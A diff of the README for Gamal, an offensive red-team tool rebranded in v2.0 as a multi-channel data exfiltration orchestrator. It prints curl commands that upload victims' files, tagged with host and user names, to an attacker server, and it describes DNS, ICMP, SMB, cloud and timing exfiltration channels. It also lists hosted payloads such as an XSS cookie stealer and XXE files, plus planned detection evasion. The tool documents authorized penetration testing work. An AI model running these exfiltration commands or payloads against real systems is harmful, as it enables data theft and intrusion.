@@ -1,6 +1,6 @@
-# Gamal
+# Gamal v2.0
 
-A tiny flask app for helping red-teamers, purple teamers, and pentesters in delivery, mass data exfiltration, and some attacks (OOB communications, SSRF, XXE, XSS, Session Hijacking, Session Riding).
+Multi-channel data exfiltration orchestrator.
 
 ## Install
 
@@ -8,103 +8,167 @@ A tiny flask app for helping red-teamers, purple teamers, and pentesters in deli
 cd /opt
 git clone github.com/Fadavvi/Gamal
 cd Gamal
-sudo apt install python3-flask #or python3 -m pip install flask
-python3 gamal.py
-```  
+pip install fastapi uvicorn python-multipart pyyaml werkzeug dnslib aiosmtpd impacket cryptography 2>/dev/null || true
+```
+
+## Quick Start
+
+```bash
+# Default - always HTTPS (auto-generated self-signed cert)
+python main.py --port 1337 --ip 0.0.0.0
+
+# With user-provided certificate/key
+python main.py --cert fullchain.pem --key private.key --port 443 --ip 0.0.0.0
+
+# With DNS channel enabled
+python main.py --channels dns,smb --port 1337
+
+# With a custom config file
+python main.py --config /path/to/my-config.yaml
+```
+
+> **Note:** Gamal v2.0 runs HTTPS by default. Omit `--cert`/`--key` to use a freshly generated self-signed certificate (valid for 365 days). Provide both flags to use your own PEM files.
 
 ## Arguments
 
 ```
-  -h, --help       show this help message and exit
-  --log LOG        Path to the log file
-  --port PORT      Port / HTTPs
-  --ip IP          IP e.g.: 0.0.0.0 or 127.0.0.1
-  --canary CANARY  Canary token
-  --cert CERT      Your fullchain.pem file
-  --key KEY        Your SSL private key file
-  --host HOST      Your hostname or external IP address, Format: <FQDN>:<PORT>
-  --delivery       Shows available files in the ./f path for delivery. Use it in combination with --host
+command       sub-command: start (default), deliver
+--log LOG     Path to log file
+--port PORT   Listening port (default: 1337)
+--ip IP       Bind address (e.g. 0.0.0.0 or 127.0.0.1)
+--canary TEXT Canary token string
+--cert PATH   Optional fullchain PEM for HTTPS (auto-generated cert used if omitted)
+--key PATH    Required only together with --cert; SSL private key file
+--host HOST   External hostname or IP (format: FQDN:PORT)
+--delivery    Show payload URLs from ./f/
+--channels LIST  Comma-separated channels to enable (dns,icmp,smtp,smb,cloud,timing)
+--crypto-key TEXT Encryption key for channels that support it (e.g. SMTP). Empty = no encryption.
+--config PATH   Path to config file (default: config.yaml)
 ```
 
-### Usage
- 
-Default configuration: IP binding: `0.0.0.0`, Port: `1337`, Log: `gamal.log`, Canary-String: `booqbooqGamal`
+## Exfiltration Channels
 
-or
+### HTTP Upload (built-in)
+```bash
+curl -k -F "file=@/path/to/file" https://IP:PORT/e/upload
+# Organize by host/user:
+curl -k -F "file=@/path/to/file" "https://IP:PORT/e/upload?host=$(hostname)&user=$(id -un)"
+```
 
-`python3 gamal.py --ip <IPADDR> --port <PORTNUM> --log <LOGPATH> --canary <YourCanaryString> [--cert <FullChain> --key <PrivateKey>] [--host <FQDN>:<YourPort> --delivery]`
+### DNS Tunneling
+Enable with `--channels dns` in config.yaml. Receiver listens on port 53 (UDP), decodes hex-encoded subdomain labels into files under `received/dns/`.
 
-Then you can use your IP & Port in your payloads.
+### ICMP Tunneling
+Enable with `--channels icmp`. Raw socket receiver detects p0s protocol signatures and saves payloads to `received/icmp/`. Requires root.
 
-## Delivery
+### SMB Share
+Enable with `--channels smb`. Hosts anonymous share named `EXFIL` at `received/smb/`. Targets copy files via `copy \\gamal_ip\EXFIL\` or `net use X: \\gamal_ip\EXFIL`.
 
-***Note:*** Add your files in `/f` folder ==>  `http://IP:PORT/f/<Your-FileName>`
+### Cloud Storage Proxy
+When one or more channels (DNS, SMB, etc.) receive an exfiltrated file, Gamal fans out that file to every backend listed in `backends`. Enable with:
 
-### Paylods
+```yaml
+channels:
+  cloud:
+    enabled: true
+    backends: [s3, github]   # files go to ALL configured backends
+    creds:
+      s3:     {bucket_name: "my-bucket", credentials_file: "/path/to/creds"}
+      github: {repo_token: "ghp_...", repo_name: "username/repo"}
+```
 
-`/f/xss.js` XSS Sample function
+The same file is uploaded to **every** backend simultaneously. For one-to-one pushes, use the Cloud Relay endpoint (`/e/relay/<secret>`) below instead.
 
-`/f/CORS.html` CORS sample script
-
-`/f/CSRF.html` CSRF sample page
-
-`/f/CSWSH.html` Cross-Site WebSocket Hijacking (CSWSH) script
-
-`/f/meta.jpg` XSS in Meta-data
-
-`/f/EBXXE.dtd` XXE .dtd sample file
-
-`/f/xxe1.svg` and `/f/xxe2.svg` XXE in SVG file
-
-### Gamal helper script (additional tools)
-
-It downloads and categorizes the most common tools for delivering to the targets (Windows / Linux / macOS)
-
-- [Mimikatz](https://github.com/gentilkiwi/mimikatz/)
-- [SharpCollection](https://github.com/Flangvik/SharpCollection/) -- Read the README file before you use it in your operations.
-- [Ligolo-ng](https://github.com/nicocha30/ligolo-ng/) -- agent and proxy
-- [PEASS-ng](https://github.com/peass-ng/PEASS-ng/)
-- [AzureHound](https://github.com/SpecterOps/AzureHound)
-- [Traitor](https://github.com/liamg/traitor)
-- [Ncat](https://nmap.org/ncat/)
-- Basic webshells (asp / aspx / jsp / php)
-
-## Data exfiltration
-
-### Linux / MacOS
+### Cloud Relay
+Configure one cloud provider in `config.yaml` under `[cloud_relay]`. The server prints the relay URL at startup:
 
 ```bash
-curl -k -F "file=@<PathToYourFile>" https://<GamalIP>:<GamalPort>/e/upload
+[gamal] Cloud relay: https://0.0.0.0:1337/e/relay/<secret>
 ```
 
-### Windows
-
-```powershell
-Remove-Item alias:curl -ErrorAction SilentlyContinue; curl -k -F "file=@C:\<PathToYourFile>" https://<GamalIP>:<GamalPort>/e/upload
-```
-
-### Special Parameters
-
-If you use `user` and `host` parameters in the upload URL, they will be used in the file name. It'll help you identify the owner of the files more easily. Example:
+Push any file directly to your cloud (same pattern as regular upload):
 
 ```bash
-curl -k -F "file=@/opt/secrets.txt" "https://127.0.0.1:1337/e/upload?host=$(hostname)&user=$(id -un)"
+curl -k -F "file=@/path/to/file" "https://IP:PORT/e/relay/<SECRET>"
 ```
 
-outputfile:
+#### Required configuration by provider
 
-`received/{host}/{user}--{request.remote_addr}-{RealFileName}`
+One of these three must be set; the others should be left blank:
+
+**AWS S3** - use either `credentials_file` or inline keys:
+
+```yaml
+# Option 1: credentials file (e.g. from AWS CLI 'aws configure export-credentials')
+cloud_relay:
+  enabled: true
+  backend: s3
+  creds:
+    s3: {bucket_name: "my-bucket", credentials_file: "/path/to/aws_creds"}
+
+# Option 2: inline keys (if no credentials file)
+cloud_relay:
+  enabled: true
+  backend: s3
+  creds:
+    s3: {bucket_name: "my-bucket", aws_key: "YOUR_KEY", aws_secret: "YOUR_SECRET"}
+```
+
+**Google Cloud Storage**
+```yaml
+cloud_relay:
+  enabled: true
+  backend: gcs
+  creds:
+    gcs: {bucket_name: "my-bucket", credentials_path: "/path/to/creds.json"}
+```
+
+**GitHub Contents API**
+```yaml
+cloud_relay:
+  enabled: true
+  backend: github
+  creds:
+    github: {repo_token: "ghp_...", repo_name: "username/repo"}
+```
+
+#### Other parameters
+
+| Parameter | Description |
+|-----------|-------------|
+| `enabled` | Set to `true` to enable the relay endpoint |
+| `backend` | Exactly one of `s3`, `gcs`, or `github` |
+| `url_secret` | URL path secret - leave empty to auto-generate, or set a custom value |
+| `bucket_name` | Storage bucket name (S3/GCS) or ignored (GitHub) |
+| `credentials_path` | GCS service-account JSON file path (GCS only) |
+| `credentials_file` | AWS IAM credential file path (`~/.aws/credentials` format, S3 only) |
+| `aws_key` / `aws_secret` | AWS access key and secret (S3 only) |
+| `repo_token` / `repo_name` | GitHub PAT and `owner/repo` format (GitHub only) |
+
+### Timing Channel
+Enable with `--channels timing`. Low-bandwidth channel using inter-request timing encoding (short=0, long=1).
+
+## Payload Delivery
+
+Add files to `/f` folder → accessible at `https://IP:PORT/f/<filename>`
+
+| Endpoint | Description |
+|----------|-------------|
+| `/f/xss.js` | XSS cookie stealer |
+| `/f/CORS.html` | CORS exploit POC |
+| `/f/CSRF.html` | CSRF auto-submit page |
+| `/f/CSWSH.html` | WebSocket hijacking |
+| `/f/meta.jpg` | XSS in EXIF metadata |
+| `/f/EBXXE.dtd` | XXE DTD payload |
+| `/f/xxe1.svg`, `/f/xxe2.svg` | XXE via SVG |
+
+Helper script (`gamal-helper.sh`) downloads Windows/Linux/macOS/webshell attack tools.
 
 ## Disclaimer
 
- This tool is intended for use only in a legal and legitimate manner. Unfortunately, there is no way to build offensive tools useful to the legitimate infosec industry while simultaneously preventing malicious actors from abusing them.
+This tool is intended for use only in a legal and legitimate manner (authorized red-team exercises, penetration testing with written consent).
 
-## To do
+## To Do
 
-- [ ] DNS exfiltration capability
-- [ ] ICMP exfiltration capability
-- [ ] SMB / SMTP / Cloud Storage
 - [ ] Steganography (Image LSB, audio phase encoding, protocol header obfuscation)
-- [X] Improving the logging format
-- [ ] Adding more tools to the helper script
-- [ ] Detection evasion (Traffic shaping, TLS fingerprint spoofing, LotL, decoy traffic )
+- [ ] Detection evasion (Traffic shaping, TLS fingerprint spoofing, LotL, decoy traffic)
